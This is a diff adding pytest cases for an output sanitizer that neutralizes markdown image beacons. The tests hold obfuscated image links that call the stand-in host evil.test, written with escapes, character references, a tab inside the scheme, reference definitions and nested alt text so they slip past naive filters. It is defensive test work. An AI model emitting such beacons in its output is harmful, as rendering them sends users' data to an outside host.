@@ -177,3 +177,47 @@ def test_reference_images_without_remote_definition_are_kept(raw):
     out = OutputSanitizer.sanitize(raw, SandboxPolicy())
     assert out.beacons_removed == []
     assert out.cleaned_text == raw
+
+
+@pytest.mark.parametrize(
+    "raw",
+    [
+        "![t](https\\://evil.test/p?t=1)",
+        "![t](&#104;ttps://evil.test/p?t=1)",
+        "![t](https:&#47;&#47;evil.test/p?t=1)",
+        "![t](&#x2F;/evil.test/p?t=1)",
+        "![t](<https&colon;//evil.test/p?t=1>)",
+        "![t](ht&#9;tps://evil.test/p?t=1)",
+    ],
+)
+def test_markdown_beacons_written_with_escapes_or_references_are_neutralized(raw):
+    # CommonMark decodes backslash escapes and character references in a
+    # link destination, so each of these fetches https://evil.test/p?t=1.
+    out = OutputSanitizer.sanitize(raw, SandboxPolicy())
+    assert len(out.beacons_removed) == 1
+    assert out.beacons_removed[0].endswith("//evil.test/p?t=1")
+    assert out.cleaned_text == "[BEACON NEUTRALIZED: t]"
+
+
+def test_reference_definition_written_with_references_is_a_beacon():
+    raw = "![t][1]\n\n[1]: &#104;ttps://evil.test/p?t=1"
+    out = OutputSanitizer.sanitize(raw, SandboxPolicy())
+    assert out.beacons_removed == ["https://evil.test/p?t=1"]
+    assert "![" not in out.cleaned_text
+
+
+@pytest.mark.parametrize(
+    "raw",
+    ["![logo](logo&#46;png)", "![a\\_b](docs/a\\_b.png)", "![x](./img/&amp;.png 'T')"],
+)
+def test_local_images_with_escapes_or_references_are_kept(raw):
+    out = OutputSanitizer.sanitize(raw, SandboxPolicy())
+    assert out.beacons_removed == []
+    assert out.cleaned_text == raw
+
+
+def test_beacon_inside_the_alt_text_of_a_local_image_is_still_neutralized():
+    raw = "![see ![t](https://evil.test/p?t=1)](logo.png)"
+    out = OutputSanitizer.sanitize(raw, SandboxPolicy())
+    assert out.beacons_removed == ["https://evil.test/p?t=1"]
+    assert out.cleaned_text == "![see [BEACON NEUTRALIZED: t]](logo.png)"
